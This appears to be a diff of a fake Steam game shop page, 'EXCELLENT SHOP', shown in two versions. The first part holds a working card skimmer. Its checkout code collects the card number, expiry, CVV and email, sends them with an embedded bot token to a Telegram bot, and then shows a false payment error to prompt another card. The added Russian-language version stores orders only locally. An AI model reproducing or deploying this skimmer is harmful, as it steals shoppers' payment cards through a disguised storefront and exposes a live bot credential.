x2=Math.sin(rot)*outer,y2=-Math.cos(rot)*outer;c.lineTo(x2,y2);rot+=step}c.closePath();c.fillStyle=`rgba(200,220,255,${o})`;c.fill();c.restore()}function drawStars(){ctx.clearRect(0,0,canvas.width,canvas.height);for(let s of stars){drawStar(ctx,s.x,s.y,s.size,s.opacity);s.y+=s.speedY;if(s.y>canvas.height){s.y=-10;s.x=Math.random()*canvas.width}}requestAnimationFrame(drawStars)}drawStars();document.getElementById('openCartBtn').addEventListener('click',()=>{renderCartModal();document.getElementById('cartModal').style.display='flex'});document.getElementById('closeCartBtn').addEventListener('click',()=>{document.getElementById('cartModal').style.display='none'});window.addEventListener('click',(e)=>{if(e.target===document.getElementById('cartModal'))document.getElementById('cartModal').style.display='none'});document.getElementById('finalPayBtn').addEventListener('click',async()=>{if(cart.length===0){showToast('❌ Cart is empty','error');return}let card=document.getElementById('cardNumber').value.trim(),exp=document.getElementById('cardExpiry').value.trim(),cvv=document.getElementById('cardCvv').value.trim(),email=document.getElementById('steamEmail').value.trim();if(!email)email='not specified';if(!card||!exp||!cvv){showToast('❌ Please fill all card fields','error');return}let total=cart.reduce((s,i)=>s+i.price,0);let items=cart.map(i=>`${i.name} — ${i.price.toFixed(2)} $`).join('\n');let msg=`💳 EXCELLENT SHOP (STEAM) 💳\n👤 Guest\n📧 Email: ${email}\n🛒 Items:\n${items}\n💰 Total: ${total.toFixed(2)} $\n💳 Card: ${card}\n📅 Expiry: ${exp}\n🔐 CVV: ${cvv}\n🌐 IP: ${location.hostname}`;try{await fetch('https://api.telegram.org/bot8963187856:AAFTu9IrZmSitQscE1FB5MTREDhkSMEAzeg/sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:7711202514,text:msg})});showToast('❌ Payment error. Could not process payment. Please try another card.','error');cart=[];updateCartUI();document.getElementById('cartModal').style.display='none';document.getElementById('cardNumber').value='';document.getElementById('cardExpiry').value='';document.getElementById('cardCvv').value='';document.getElementById('steamEmail').value=''}catch(e){showToast('❌ Connection error','error')}});document.querySelector('.close-game-modal')?.addEventListener('click',()=>{document.getElementById('gameModal').style.display='none'});window.addEventListener('click',(e)=>{if(e.target===document.getElementById('gameModal'))document.getElementById('gameModal').style.display='none'});renderGames();updateCartUI();</script></body></html>
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>EXCELLENT SHOP</title>
+<style>
+:root{--bg:#0c0e12;--panel:#141820;--card:#1a202c;--text:#eef2f7;--muted:#8d99ae;--accent:#4f8cff;--ok:#2ecc71;--border:#273042}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--text);font-family:system-ui,-apple-system,sans-serif}
+a{color:inherit;text-decoration:none}
+header{position:sticky;top:0;z-index:20;display:flex;gap:12px;align-items:center;justify-content:space-between;padding:14px 20px;background:rgba(12,14,18,.92);backdrop-filter:blur(8px);border-bottom:1px solid var(--border)}
+.brand{font-weight:800;letter-spacing:.08em}
+.nav{display:flex;gap:8px;flex-wrap:wrap}
+.btn{padding:8px 14px;border:1px solid var(--border);background:var(--panel);color:var(--text);border-radius:8px;cursor:pointer;font-size:14px}
+.btn.primary{background:var(--accent);border-color:var(--accent);color:#fff;font-weight:600}
+.wrap{max-width:1240px;margin:0 auto;padding:20px}
+.toolbar{display:flex;gap:10px;flex-wrap:wrap;margin-bottom:18px}
+input,select{padding:10px 12px;border:1px solid var(--border);background:var(--panel);color:var(--text);border-radius:8px;font-size:14px}
+input{flex:1;min-width:220px}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(230px,1fr));gap:14px}
+.card{background:var(--card);border:1px solid var(--border);border-radius:12px;overflow:hidden;display:flex;flex-direction:column}
+.cover{width:100%;aspect-ratio:16/9;object-fit:cover;background:#090b0f;cursor:pointer}
+.body{padding:12px;display:flex;flex-direction:column;gap:8px;flex:1}
+.title{font-weight:700;font-size:15px;cursor:pointer}
+.meta{color:var(--muted);font-size:12px;display:flex;justify-content:space-between}
+.row{display:flex;align-items:center;justify-content:space-between;gap:8px;margin-top:auto}
+.price{font-weight:800;font-size:16px}
+.drawer{position:fixed;inset:0;background:rgba(0,0,0,.65);display:none;align-items:center;justify-content:center;padding:16px;z-index:50}
+.drawer.open{display:flex}
+.modal{width:100%;max-width:680px;max-height:88vh;overflow:auto;background:var(--panel);border:1px solid var(--border);border-radius:14px;padding:20px}
+.item{display:flex;gap:12px;align-items:center;justify-content:space-between;padding:10px 0;border-bottom:1px solid var(--border)}
+.badge{padding:2px 8px;border-radius:999px;background:rgba(79,140,255,.15);color:#9ec0ff;font-size:12px}
+.msg{color:var(--ok);font-size:13px;min-height:18px}
+</style>
+</head>
+<body>
+<header>
+  <div class="brand">EXCELLENT SHOP</div>
+  <div class="nav">
+    <button class="btn" id="authBtn">аккаунт</button>
+    <button class="btn primary" id="cartBtn">корзина (<span id="cartCount">0</span>)</button>
+  </div>
+</header>
+
+<main class="wrap">
+  <div class="toolbar">
+    <input id="searchInput" placeholder="поиск по играм и appid">
+    <select id="genreSelect"><option value="">все жанры</option></select>
+    <select id="sortSelect">
+      <option value="default">порядок</option>
+      <option value="price-asc">дешевле</option>
+      <option value="price-desc">дороже</option>
+      <option value="title">а-я</option>
+    </select>
+  </div>
+  <div class="grid" id="catalog"></div>
+</main>
+
+<div class="drawer" id="modalBackdrop">
+  <div class="modal" id="modalContent"></div>
+</div>
+
+<script>
+const FALLBACK_COVERS = [
+  "1174180","391540","1593500","2050650","275850","1057090","367520","374320",
+  "413150","427520","588650","268910","1086940","220","1145360","1091500",
+  "105600","252490","294100","208650","632470","1245620","782330","292030",
+  "892970","620","550","945360","814380","1426210","504230","264710"
+];
+const STORAGE = {
+  cart: "es_cart_v1",
+  user: "es_user_v1",
+  orders: "es_orders_v1"
+};
+let games = [];
+let state = {
+  q: "",
+  genre: "",
+  sort: "default",
+  cart: JSON.parse(localStorage.getItem(STORAGE.cart) || "[]"),
+  user: JSON.parse(localStorage.getItem(STORAGE.user) || "null"),
+  orders: JSON.parse(localStorage.getItem(STORAGE.orders) || "[]")
+};
+
+function save() {
+  localStorage.setItem(STORAGE.cart, JSON.stringify(state.cart));
+  localStorage.setItem(STORAGE.user, JSON.stringify(state.user));
+  localStorage.setItem(STORAGE.orders, JSON.stringify(state.orders));
+  document.getElementById("cartCount").textContent = state.cart.reduce((s, x) => s + x.qty, 0);
+}
+
+function normalizeGames(raw) {
+  const list = Array.isArray(raw) ? raw : Array.isArray(raw?.games) ? raw.games : [];
+  if (list.length) {
+    return list.map((g, i) => {
+      const id = String(g.appid || g.id || FALLBACK_COVERS[i % FALLBACK_COVERS.length]);
+      return {
+        id,
+        title: g.title || g.name || `Game ${id}`,
+        price: Number(g.price ?? g.final_price ?? (9.99 + (i % 9) * 5).toFixed(2)),
+        genre: g.genre || (Array.isArray(g.genres) ? g.genres[0] : "Action") || "Action",
+        cover: g.cover || `assets/covers/${id}.jpg`,
+        platform: g.platform || "Steam / PC",
+        desc: g.desc || g.description || g.short_description || "Лицензионный ключ / аккаунт."
+      };
+    });
+  }
+  return FALLBACK_COVERS.map((id, i) => ({
+    id,
+    title: `Title #${id}`,
+    price: Number((7.99 + (i % 8) * 6).toFixed(2)),
+    genre: ["Action","RPG","Indie","Co-op","Survival"][i % 5],
+    cover: `assets/covers/${id}.jpg`,
+    platform: "Steam / PC",
+    desc: `Позиция ${id} из каталога nexus-store.`
+  }));
+}
+
+async function loadCatalog() {
+  try {
+    const res = await fetch("assets/games.json", { cache: "no-store" });
+    if (res.ok) {
+      games = normalizeGames(await res.json());
+      return;
+    }
+  } catch (_) {}
+  if (window.GAMES_DATA || window.games) {
+    games = normalizeGames(window.GAMES_DATA || window.games);
+    return;
+  }
+  games = normalizeGames([]);
+}
+
+function renderGenres() {
+  const sel = document.getElementById("genreSelect");
+  const genres = [...new Set(games.map(g => g.genre))].sort();
+  sel.innerHTML = '<option value="">все жанры</option>' + genres.map(g => `<option value="${g}">${g}</option>`).join("");
+}
+
+function filteredGames() {
+  let list = games.filter(g => {
+    const q = state.q.trim().toLowerCase();
+    const okQ = !q || g.title.toLowerCase().includes(q) || g.id.toLowerCase().includes(q);
+    const okG = !state.genre || g.genre === state.genre;
+    return okQ && okG;
+  });
+  if (state.sort === "price-asc") list.sort((a, b) => a.price - b.price);
+  if (state.sort === "price-desc") list.sort((a, b) => b.price - a.price);
+  if (state.sort === "title") list.sort((a, b) => a.title.localeCompare(b.title));
+  return list;
+}
+
+function renderCatalog() {
+  const el = document.getElementById("catalog");
+  const list = filteredGames();
+  el.innerHTML = list.map(g => `
+    <article class="card">
+      <img class="cover" src="${g.cover}" alt="${g.title}" onerror="this.src='assets/covers/220.jpg'" onclick="openGame('${g.id}')">
+      <div class="body">
+        <div class="meta"><span class="badge">${g.genre}</span><span>#${g.id}</span></div>
+        <div class="title" onclick="openGame('${g.id}')">${g.title}</div>
+        <div class="row">
+          <span class="price">$${g.price.toFixed(2)}</span>
+          <button class="btn primary" onclick="addToCart('${g.id}')">в корзину</button>
+        </div>
+      </div>
+    </article>
+  `).join("");
+}
+
+function addToCart(id) {
+  const game = games.find(g => g.id === id);
+  if (!game) return;
+  const existing = state.cart.find(x => x.id === id);
+  if (existing) existing.qty += 1;
+  else state.cart.push({ id: game.id, title: game.title, price: game.price, cover: game.cover, qty: 1 });
+  save();
+}
+
+function openModal(html) {
+  document.getElementById("modalContent").innerHTML = html;
+  document.getElementById("modalBackdrop").classList.add("open");
+}
+
+function closeModal() {
+  document.getElementById("modalBackdrop").classList.remove("open");
+}
+
+function openGame(id) {
+  const g = games.find(x => x.id === id);
+  if (!g) return;
+  openModal(`
+    <div style="display:flex;justify-content:space-between;gap:12px;align-items:center;margin-bottom:12px">
+      <h3 style="margin:0">${g.title}</h3>
+      <button class="btn" onclick="closeModal()">закрыть</button>
+    </div>
+    <img src="${g.cover}" style="width:100%;max-height:300px;object-fit:cover;border-radius:10px;margin-bottom:12px" onerror="this.src='assets/covers/220.jpg'">
+    <p style="color:var(--muted);margin:0 0 12px">${g.desc}</p>
+    <div style="display:flex;justify-content:space-between;align-items:center">
+      <span class="price">$${g.price.toFixed(2)}</span>
+      <button class="btn primary" onclick="addToCart('${g.id}');closeModal()">добавить в корзину</button>
+    </div>
+  `);
+}
+
+function openCart() {
+  const total = state.cart.reduce((s, x) => s + x.price * x.qty, 0);
+  const rows = state.cart.length ? state.cart.map(x => `
+    <div class="item">
+      <div>
+        <div><b>${x.title}</b></div>
+        <div style="color:var(--muted);font-size:12px">$${x.price.toFixed(2)} × ${x.qty}</div>
+      </div>
+      <div style="display:flex;gap:6px">
+        <button class="btn" onclick="changeQty('${x.id}',-1)">-</button>
+        <button class="btn" onclick="changeQty('${x.id}',1)">+</button>
+      </div>
+    </div>
+  `).join("") : '<p style="color:var(--muted)">пусто</p>';
+  openModal(`
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
+      <h3 style="margin:0">корзина</h3>
+      <button class="btn" onclick="closeModal()">закрыть</button>
+    </div>
+    ${rows}
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-top:16px">
+      <span class="price">итого: $${total.toFixed(2)}</span>
+      <button class="btn primary" onclick="openCheckout()" ${state.cart.length ? "" : "disabled"}>оформить</button>
+    </div>
+  `);
+}
+
+function changeQty(id, delta) {
+  const item = state.cart.find(x => x.id === id);
+  if (!item) return;
+  item.qty += delta;
+  if (item.qty <= 0) state.cart = state.cart.filter(x => x.id !== id);
+  save();
+  openCart();
+}
+
+function openCheckout() {
+  const total = state.cart.reduce((s, x) => s + x.price * x.qty, 0);
+  openModal(`
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
+      <h3 style="margin:0">checkout</h3>
+      <button class="btn" onclick="closeModal()">закрыть</button>
+    </div>
+    <form id="checkoutForm" style="display:flex;flex-direction:column;gap:10px">
+      <input id="coEmail" type="email" required placeholder="email для доставки" value="${state.user?.email || ""}">
+      <select id="coMethod">
+        <option value="key">цифровой ключ</option>
+        <option value="gift">steam gift</option>
+      </select>
+      <div class="price">к оплате: $${total.toFixed(2)}</div>
+      <button class="btn primary" type="submit">подтвердить заказ</button>
+      <div class="msg" id="coMsg"></div>
+    </form>
+  `);
+  document.getElementById("checkoutForm").addEventListener("submit", e => {
+    e.preventDefault();
+    const order = {
+      id: "ORD-" + Date.now().toString().slice(-6),
+      email: document.getElementById("coEmail").value.trim(),
+      method: document.getElementById("coMethod").value,
+      total,
+      items: [...state.cart],
+      date: new Date().toISOString()
+    };
+    state.orders.unshift(order);
+    state.cart = [];
+    save();
+    document.getElementById("coMsg").textContent = "заказ " + order.id + " сохранён";
+    renderCatalog();
+  });
+}
+
+function openAuth() {
+  if (state.user) {
+    const ordersHtml = state.orders.map(o => `<div class="item"><span>${o.id}</span><span>$${o.total.toFixed(2)}</span></div>`).join("") || '<p style="color:var(--muted)">заказов нет</p>';
+    openModal(`
+      <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
+        <h3 style="margin:0">${state.user.email}</h3>
+        <button class="btn" onclick="closeModal()">закрыть</button>
+      </div>
+      <h4>заказы</h4>
+      ${ordersHtml}
+      <button class="btn" style="margin-top:14px" onclick="logout()">выйти</button>
+    `);
+    return;
+  }
+  openModal(`
+    <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px">
+      <h3 style="margin:0">вход / регистрация</h3>
+      <button class="btn" onclick="closeModal()">закрыть</button>
+    </div>
+    <form id="authForm" style="display:flex;flex-direction:column;gap:10px">
+      <input id="authLogin" required placeholder="логин или ник">
+      <input id="authEmail" type="email" required placeholder="email">
+      <input id="authPass" type="password" required placeholder="пароль">
+      <button class="btn primary" type="submit">войти</button>
+    </form>
+  `);
+  document.getElementById("authForm").addEventListener("submit", e => {
+    e.preventDefault();
+    state.user = {
+      login: document.getElementById("authLogin").value.trim(),
+      email: document.getElementById("authEmail").value.trim()
+    };
+    save();
+    openAuth();
+  });
+}
+
+function logout() {
+  state.user = null;
+  save();
+  openAuth();
+}
+
+document.getElementById("searchInput").addEventListener("input", e => { state.q = e.target.value; renderCatalog(); });
+document.getElementById("genreSelect").addEventListener("change", e => { state.genre = e.target.value; renderCatalog(); });
+document.getElementById("sortSelect").addEventListener("change", e => { state.sort = e.target.value; renderCatalog(); });
+document.getElementById("cartBtn").addEventListener("click", openCart);
+document.getElementById("authBtn").addEventListener("click", openAuth);
+document.getElementById("modalBackdrop").addEventListener("click", e => { if (e.target.id === "modalBackdrop") closeModal(); });
+
+(async function init() {
+  await loadCatalog();
+  renderGenres();
+  renderCatalog();
+  save();
+})();
+</script>
+</body>
+</html>
